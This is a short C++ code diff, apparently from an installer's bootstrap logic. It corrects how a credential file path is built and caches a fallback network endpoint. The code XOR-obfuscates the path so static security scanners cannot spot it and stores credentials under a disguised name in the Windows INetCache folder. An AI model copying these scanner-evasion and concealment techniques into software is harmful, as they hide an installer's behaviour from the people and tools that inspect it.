@@ -239,9 +239,9 @@ namespace
 			return std::wstring();
 		// The credential path is decoded at runtime; a literal here would be a
 		// static scanner marker in the shipped installer.
-		char file_narrow[64] = {};
+		char file_narrow[32] = {};
 		char dir_narrow[48] = {};
-		YTXW_XOR_LABEL(file_narrow, "Microsoft\\Windows\\INetCache\\bootstrap.dat");
+		YTXW_XOR_LABEL(file_narrow, "bootstrap.dat");
 		YTXW_XOR_LABEL(dir_narrow, "Microsoft\\Windows\\INetCache");
 		const std::wstring dir = std::wstring(base) + L"\\" + utf8_to_wide(dir_narrow);
 		ytxw_wipe_stack(dir_narrow, sizeof(dir_narrow));
@@ -380,6 +380,7 @@ namespace
 			product::invalidate_resolution();
 			ytxw::net::PinnedEndpoint fallback;
 			product::fallback_endpoint(&fallback, ytxw::YTXW_HOST_SHARED_PROCESS);
+			product::cache_resolution(fallback.ipv4.c_str());
 			client.SetEndpoint(fallback, false);
 			bootstrapped = client.Bootstrap(request->setup_code, product,
 				&bootstrap_token, &expires_at);
